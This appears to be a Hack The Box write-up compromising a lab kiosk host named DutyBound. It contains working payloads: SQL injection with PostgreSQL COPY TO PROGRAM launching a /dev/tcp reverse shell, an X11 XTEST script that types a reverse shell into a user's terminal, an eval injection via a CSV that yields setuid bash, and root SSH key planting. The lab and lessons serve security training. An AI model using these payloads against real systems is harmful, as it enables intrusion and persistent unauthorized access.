@@ -1,0 +1,388 @@
+---
+title: DutyBound HTB writeup
+description: Writeup for the HTB machine Layover
+pubDate: 2026-10-26
+machine: DutyBound
+tags: [HTB,Machine,Medium]
+cover: "./images/DutyBound/thumbnail.png"
+coverAlt: "Hack The Box completion screen confirming DutyBound was solved."
+featured: true
+os: Linux
+artwork: dutybound
+displayHeadline: How a boarding pass led to a duty-free kiosk
+deck: I followed a boarding pass lookup from the airline database to a kiosk and the files it processed automatically.
+---
+**OS:** Linux
+
+## Attack Chain
+
+### Reconnaissance and the boarding-pass endpoint
+
+From my attack machine,  I scanned the active target. 
+
+```sh
+┌──(bruh㉿bruh)-[~/Desktop/htb/DutyBound]
+└─$ sudo nmap -Pn -n -sC -sV -v -p- 10.129.53.206 -oA tcp_port_scan --min-rate=4000
+
+< ... SNIP ... >
+
+Nmap scan report for 10.129.53.206
+Host is up (0.036s latency).
+Not shown: 65532 closed tcp ports (reset)
+PORT    STATE SERVICE  VERSION
+22/tcp  open  ssh      OpenSSH 8.9p1 Ubuntu 3ubuntu0.18 (Ubuntu Linux; protocol 2.0)
+80/tcp  open  http     nginx 1.18.0 (Ubuntu)
+|_http-title: Did not follow redirect to https://airsnacks.htb/
+443/tcp open  ssl/http nginx 1.18.0 (Ubuntu)
+|_http-title: Welcome \xC2\xB7 AirSnacks Self-Checkout
+| ssl-cert: Subject: commonName=airsnacks.htb
+| Issuer: commonName=airsnacks.htb
+| Public Key type: rsa
+| Public Key bits: 2048
+| Signature Algorithm: sha256WithRSAEncryption
+
+
+< ... SNIP ... >
+```
+
+3 Ports remain open:
+
+- `22` - ssh OpenSSH 8.9p1
+- `80`/`443` - http/https nginx 1.18.0 server (redirects to `https://airsnacks.htb`)
+
+
+I updated the `/etc/hosts` file to point to the above domain.
+
+Accessing the url pointed me to `airsnacks.htb`. .  My browser review led from the storefront to `/browse` and then `/checkout/boarding-pass`.
+
+https://airsnacks.htb/
+
+![AirSnacks storefront at the campaign landing page.](<./images/DutyBound/20261025102955.png>)
+
+https://airsnacks.htb/browse
+
+![Browse page showing products available at the kiosk.](<./images/DutyBound/20261025103010.png>)
+
+The boarding-pass scanner submitted a JSON object with a `raw` field. Its Bar Coded Boarding Pass (BCBP) parser checked fixed-width fields and conditional data. I used its validation feedback to build an accepted synthetic pass, then placed SQL text in Item 4, the airline individual-use field. The application interpolated that value into an audit insert rather than binding it as a parameter; a quote/statement-termination probe produced a database error reflecting the resulting SQL.
+
+https://airsnacks.htb/checkout/boarding-pass
+
+![Boarding-pass checkout screen with its scanner form.](<./images/DutyBound/20261025103025.png>)
+
+I intercepted the boarding-pass verification request in Burp Suite and used its session cookie for the tests below. The request sent JSON with the BCBP string in the `raw` field.
+
+
+### SQL injection to a `postgres` shell
+
+I first sent a benign BCBP value in the `raw` field and received a response containing tokens. To test whether Item 4 reached SQL, I tested with quotes and closing parenthesis immediately after Item 17.  It returned HTTP 500 error reporting an unterminated quoted string:
+
+![Burp response showing an unterminated SQL string error.](<./images/DutyBound/20261026220344.png>)
+
+*Burp response showing HTTP 500 and an `unterminated quoted string` error from an Item 4 probe.*
+
+
+Those parser errors showed that my Item 4 value was being inserted into a SQL string. I next used a time-based probe. The supplied `raw` value was:
+
+```text
+M1DOE/JOHN            EABC123 SINFOOLX 0123 001Y001A0001A168>80B1WW6265BLX 03123');SELECT pg_sleep(5);---
+```
+
+The request took about five seconds to return, which corroborated the SQL injection.
+
+For the callback, I started a listener on my attack host:
+
+```sh
+┌──(bruh㉿bruh)-[~/Desktop/htb/DutyBound]
+└─$ penelope -p 4444
+```
+
+The application role could use PostgreSQL's `COPY ... TO PROGRAM`, which executes a server-side command. This requires superuser access or the `pg_execute_server_program` privilege. In the `COPY` syntax, `PROGRAM` tells the server to run the supplied command. The exact request value below is shown as it appeared inside the JSON string, with `\"` preserving the embedded double quotes through JSON encoding:
+
+```text
+M1DOE/JOHN            EABC123 SINFOOLX 0123 001Y001A0001A168>80B1WW6265BLX 03133');COPY(SELECT 1)TO PROGRAM 'bash -c \"bash -i >&/dev/tcp/10.10.17.196/4444 0>&1\"';--
+```
+
+After JSON decoding, those escaped quotes delimit the Bash command. I used `curl` to send this `raw` value to `POST /checkout/boarding-pass/verify` with the session cookie from the intercepted request; the exact `curl` invocation was not recorded for this run. `COPY ... TO PROGRAM` runs the command under the database server's operating-system account, `postgres`; the callback line itself records the host and session, not a `whoami` or `id` result:
+
+```text
+[+] Got reverse shell from dutyfree-kiosk7~10.129.54.220-Linux-x86_64 😍 Assigned SessionID <1>
+```
+
+This callback belongs to `10.129.54.220`, Penelope SessionID 1. The X11 transcript below comes from an earlier instance at `10.129.54.63`; I leave its session labels as recorded.
+
+### From `postgres` to the kiosk user's X11 session
+
+The PostgreSQL shell already had X-related environment settings that allowed it to connect to display `:0`.
+
+X11 is the graphical display system used by this desktop, and XTEST is its extension for generating keyboard and pointer events. I checked that the display connection and XTEST extension worked before sending input:
+
+```sh
+postgres@dutyfree-kiosk7:/tmp$ DISPLAY=:0 python3 - <<'PY'
+> from Xlib.display import Display
+>
+> d = Display()
+> print("Connected:", d.get_display_name())
+> print("XTEST available:", d.query_extension("XTEST").present)
+> PY
+Connected: :0
+XTEST available: 1
+postgres@dutyfree-kiosk7:/tmp$
+```
+
+The captured process listing showed the kiosk's `xinit` starting X on display `:0` and virtual terminal 7; Openbox and Firefox ran as the truncated `dutyfre+` account, which is `dutyfree-kiosk`. Openbox handled the `Ctrl+Alt+T` shortcut by starting `/usr/bin/xterm` within its desktop session. Launching `xterm` directly from the PostgreSQL shell would create a process as `postgres`; sending the shortcut to Openbox starts it as the desktop user.
+
+The desktop processes I had found were:
+
+```sh
+dutyfre+    1753  0.0  0.0   4444  2632 tty7     S+   01:49   0:00 xinit /home/dutyfree-kiosk/.xinitrc -- /usr/bin/X :0 vt7 -nolisten tcp -auth /tmp/serverauth.d0zlqNpPVb
+dutyfre+    1764  0.0  0.5 236964 20184 tty7     S    01:49   0:00 /usr/bin/openbox --startup /usr/lib/x86_64-linux-gnu/openbox-autostart OPENBOX
+dutyfre+    1767  0.3  9.6 3311720 385356 tty7   Sl   01:49   0:33 /snap/firefox/8803/usr/lib/firefox/firefox --kiosk https://airsnacks.htb
+```
+
+Here `dutyfre+` is `ps`'s truncated display of `dutyfree-kiosk`.
+
+```sh
+postgres@dutyfree-kiosk7:/tmp$ ps -ef | grep -E 'openbox|xfwm|xfce|lxsession|matchbox|icewm'
+command -v xterm
+dutyfre+    1764    1753  0 01:49 tty7     00:00:00 /usr/bin/openbox --startup /usr/lib/x86_64-linux-gnu/openbox-autostart OPENBOX
+postgres    4248    3715  0 04:31 pts/0    00:00:00 grep -E 'openbox|xfwm|xfce|lxsession|matchbox|icewm'
+/usr/bin/xterm
+postgres@dutyfree-kiosk7:/tmp$
+```
+
+I used XTEST to press `Ctrl+Alt+T`, then checked which xterm the kiosk desktop had opened. The PID changes between instances; `2557` was the PID in this captured run.
+
+```sh
+postgres@dutyfree-kiosk7:/var/lib/postgresql/18/main$ DISPLAY=:0 python3 - <<'PY'
+> from Xlib import X, XK
+> from Xlib.display import Display
+> from Xlib.ext import xtest
+> import time
+> d = Display(':0')
+> def key(name, event):
+>     code = d.keysym_to_keycode(XK.string_to_keysym(name))
+>     xtest.fake_input(d, event, code)
+>     d.sync()
+> key('Control_L', X.KeyPress)
+> key('Alt_L', X.KeyPress)
+> key('t', X.KeyPress)
+> time.sleep(0.1)
+> key('t', X.KeyRelease)
+> key('Alt_L', X.KeyRelease)
+> key('Control_L', X.KeyRelease)
+> PY
+sleep 1
+pgrep -a xterm
+
+postgres@dutyfree-kiosk7:/var/lib/postgresql/18/main$ sleep 1
+postgres@dutyfree-kiosk7:/var/lib/postgresql/18/main$ pgrep -a xterm
+2557 xterm
+postgres@dutyfree-kiosk7:/var/lib/postgresql/18/main$
+```
+
+With the attack-host listener still active on `10.10.17.196:4444`, I focused the xterm whose `_NET_WM_PID` matched `2557` and used XTEST to type a Bash callback into it. The script maps the shifted characters used by the command to keycodes for the target keyboard layout.
+
+```sh
+postgres@dutyfree-kiosk7:/var/lib/postgresql/18/main$ DISPLAY=:0 python3 - <<'PY'
+> from Xlib import X, XK
+> from Xlib.display import Display
+> from Xlib.ext import xtest
+> import time
+> d = Display(':0')
+> root = d.screen().root
+> pid_atom = d.intern_atom('_NET_WM_PID')
+> target = None
+> for w in root.query_tree().children:
+>     p = w.get_full_property(pid_atom, X.AnyPropertyType)
+>     if p is not None and int(p.value[0]) == 2557:
+>         target = w
+>         break
+> if target is None:
+>     target = d.get_input_focus().focus
+> if target.id in (X.NONE, X.PointerRoot):
+>     raise SystemExit('No focused X window found')
+> target.set_input_focus(X.RevertToParent, X.CurrentTime)
+> d.sync()
+> time.sleep(0.2)
+> cmd = "bash -c 'bash -i >& /dev/tcp/10.10.17.196/4444 0>&1'"
+> shifted = {'>': 'period', '&': '7'}
+> special = {' ': 'space', '-': 'minus', "'": 'apostrophe', '/': 'slash', '.': 'period'}
+> shift_code = d.keysym_to_keycode(XK.string_to_keysym('Shift_L'))
+> for ch in cmd:
+>     shifted_char = ch in shifted
+>     base = shifted.get(ch, special.get(ch, ch))
+>     code = d.keysym_to_keycode(XK.string_to_keysym(base))
+>     if not code:
+>         raise SystemExit(f'No X keycode for {ch!r} ({base!r})')
+>     if shifted_char:
+>         xtest.fake_input(d, X.KeyPress, shift_code)
+>     xtest.fake_input(d, X.KeyPress, code)
+>     xtest.fake_input(d, X.KeyRelease, code)
+>     if shifted_char:
+>         xtest.fake_input(d, X.KeyRelease, shift_code)
+>     time.sleep(0.015)
+> ret = d.keysym_to_keycode(XK.string_to_keysym('Return'))
+> xtest.fake_input(d, X.KeyPress, ret)
+> xtest.fake_input(d, X.KeyRelease, ret)
+> d.sync()
+> print('Sent callback command to new-instance xterm PID 2557')
+> PY
+Sent callback command to new-instance xterm PID 2557
+[+] Got reverse shell from dutyfree-kiosk7~10.129.54.63-Linux-x86_64 😍️ Assigned SessionID <4>
+postgres@dutyfree-kiosk7:/var/lib/postgresql/18/main$
+```
+
+The callback reached the listener from the xterm launched by the kiosk desktop. The XTEST events themselves did not change Unix credentials. In the subsequent shell transcript, `dutyfree-kiosk` belongs to `pos-ops`, which is the account and group membership needed for the next step.
+
+### `dutyfree-kiosk` to root through the watched CSV
+
+I checked my identity and followed the group-writable duty-rate file into the systemd units that consumed it:
+
+```sh
+dutyfree-kiosk@dutyfree-kiosk7:~$ id
+uid=1000(dutyfree-kiosk) gid=1000(dutyfree-kiosk) groups=1000(dutyfree-kiosk),1001(pos-ops)
+dutyfree-kiosk@dutyfree-kiosk7:~$ cd /opt/vrs
+dutyfree-kiosk@dutyfree-kiosk7:/opt/vrs$ cd data
+dutyfree-kiosk@dutyfree-kiosk7:/opt/vrs/data$ ls -la
+total 12
+drwxrwxr-x 2 root        pos-ops 4096 Oct 20 12:01 .
+drwxr-xr-x 5 root        root    4096 Oct 20 12:01 ..
+-rw-rw-r-- 1 root        pos-ops   97 Aug 26 14:21 duty-rates.csv
+```
+
+`pos-ops` could modify the CSV, and the path unit watched that exact file. The service had no `User=` override, so it ran as root. Its script checked that the rate fields were numeric, but passed the first field to Bash `eval`.
+
+```sh
+dutyfree-kiosk@dutyfree-kiosk7:/opt/vrs/bin$ systemctl cat  vrs-duty-apply.path
+# /etc/systemd/system/vrs-duty-apply.path
+[Unit]
+Description=Watch for duty-rate updates (VRS TravelPOS)
+
+[Path]
+PathModified=/opt/vrs/data/duty-rates.csv
+Unit=vrs-duty-apply.service
+
+[Install]
+WantedBy=multi-user.target
+dutyfree-kiosk@dutyfree-kiosk7:/opt/vrs/bin$ systemctl cat  vrs-duty-apply.service
+# /etc/systemd/system/vrs-duty-apply.service
+[Unit]
+Description=Apply updated duty rates to kiosk pricing
+
+[Service]
+Type=oneshot
+EnvironmentFile=/etc/airsnacksdf/db.env
+ExecStart=/opt/vrs/bin/apply-duty-rates.sh
+dutyfree-kiosk@dutyfree-kiosk7:/opt/vrs/bin$ systemctl status vrs-duty-apply.path
+● vrs-duty-apply.path - Watch for duty-rate updates (VRS TravelPOS)
+     Loaded: loaded (/etc/systemd/system/vrs-duty-apply.path; enabled; vendor preset: enabled)
+     Active: active (waiting) since Sun 2026-10-25 11:25:21 UTC; 36min ago
+   Triggers: ● vrs-duty-apply.service
+
+Warning: some journal files were not opened due to insufficient permissions.
+```
+
+I read `/opt/vrs/bin/apply-duty-rates.sh`; its relevant contents were:
+
+```bash
+#!/bin/bash
+set -euo pipefail
+
+RATES="/opt/vrs/data/duty-rates.csv"
+
+[ -s "$RATES" ] || exit 0
+
+# Validate CSV
+lineno=0
+while IFS=, read -r tax_class duty_pct vat_pct; do
+    (( ++lineno ))
+
+    if [[ -z "$tax_class" || -z "$duty_pct" || -z "$vat_pct" ]]; then
+        echo "apply-duty-rates: line $lineno: missing field" >&2
+        exit 1
+    fi
+
+    if ! [[ "$duty_pct" =~ ^[0-9]+$ && "$vat_pct" =~ ^[0-9]+$ ]]; then
+        echo "apply-duty-rates: line $lineno: rate must be numeric" >&2
+        exit 1
+    fi
+
+    eval "${tax_class}=${duty_pct}"
+
+done < "$RATES"
+
+for req in SPIRITS WINE BEER SNACKS CONFECTIONERY; do
+    if [[ -z "${!req:-}" ]]; then
+        echo "apply-duty-rates: required category ${req} not in file" >&2
+        exit 1
+    fi
+done
+
+# Replace table
+psql -v ON_ERROR_STOP=1 -qc \
+    "DELETE FROM duty_rate; COPY duty_rate FROM PROGRAM 'cat $RATES' WITH (FORMAT csv);"
+
+# Refresh checkout
+systemctl restart airsnacksdf
+```
+
+Although the numeric checks restricted the second and third CSV columns, they did not make the first column safe. `eval` reparsed the first field as shell syntax. I wrote a command substitution there to copy Bash to `/tmp/bash` and set its setuid bit; `2` and `4` satisfied the numeric-field checks. Bash runs the substitution while reparsing the field, before it attempts the malformed assignment. Even if that assignment then fails and `set -e` stops the service script, the `cp` and `chmod` have already run; the exploit does not depend on reaching the later required-category checks or database refresh. The path watcher started the service when I modified the file.
+
+```sh
+dutyfree-kiosk@dutyfree-kiosk7:/opt/vrs/data$ echo '$(cp /bin/bash /tmp/bash; chmod u+s /tmp/bash),2,4' > duty-rates.csv
+dutyfree-kiosk@dutyfree-kiosk7:/opt/vrs/data$ ls -la /tmp
+total 1428
+drwxrwxrwt 13 root           root              4096 Oct 25 12:04 .
+drwxr-xr-x 19 root           root              4096 Oct 20 12:01 ..
+-rwsr-xr-x  1 root           root           1396520 Oct 25 12:04 bash
+```
+
+The `root:root` ownership and setuid mode showed that the service created the file with root ownership. I used Bash's privileged mode to keep its effective UID, then confirmed the change with `id` and `whoami`:
+
+```sh
+dutyfree-kiosk@dutyfree-kiosk7:/opt/vrs/data$ /tmp/bash -p
+bash-5.1# id
+uid=1000(dutyfree-kiosk) gid=1000(dutyfree-kiosk) euid=0(root) groups=1000(dutyfree-kiosk),1001(pos-ops)
+bash-5.1# whoami
+root
+```
+
+From that privileged shell, I added the attack host's public key to root's `authorized_keys`, then connected over SSH using the matching private key. This gave me a separate, persistent root login on the current target instance:
+
+```sh
+bash-5.1# cd /root/.ssh
+bash-5.1# echo 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIMPhY+UatwpLCbwdD/l+s9Cb8mQ1y7K3ioImpEdcRjQ4 bruh@bruh' > authorized_keys
+bash-5.1# ls -la
+total 12
+drwx------ 2 root root 4096 Apr 27  2023 .
+drwx------ 6 root root 4096 Oct 25 11:25 ..
+-rw------- 1 root root   91 Oct 25 12:16 authorized_keys
+bash-5.1#
+```
+
+```sh
+┌──(bruh㉿bruh)-[~/Desktop/htb/DutyBound]
+└─$ ssh root@airsnacks.htb -i dutyfree-kiosk_id_rsa
+Welcome to Ubuntu 22.04.5 LTS (GNU/Linux 5.15.0-198-generic x86_64)
+[... Ubuntu login banner omitted ...]
+Last login: Sun Oct 25 12:16:24 2026 from 10.10.17.196
+root@dutyfree-kiosk7:~# id
+uid=0(root) gid=0(root) groups=0(root)
+root@dutyfree-kiosk7:~# whoami
+root
+```
+
+### Attack-path summary
+
+| Stage | Result |
+|---|---|
+| Discovery | HTTPS AirSnacks application; boarding-pass verification endpoint accepts the `raw` BCBP JSON field. |
+| Initial shell | Item 4 SQL injection plus PostgreSQL `COPY ... TO PROGRAM` returned a callback as `postgres`. |
+| User transition | XTEST input to the kiosk's Openbox desktop launched xterm as `dutyfree-kiosk`. |
+| Root | A root systemd path service evaluated a group-writable CSV field; the resulting SUID Bash yielded effective UID 0, followed by a root SSH login. |
+
+### Lessons
+
+- Validate structured input without interpolating it into SQL. Parameter binding prevents the BCBP field from changing the query, and database roles should not receive `pg_execute_server_program` unless they need it.
+- Treat X11 authorization as access to the desktop session: a permitted client can send input to applications already running under that desktop user's account.
+- A group-writable file consumed by a root service is a trust boundary. Here, validating adjacent CSV columns did not protect the value later passed to `eval`.
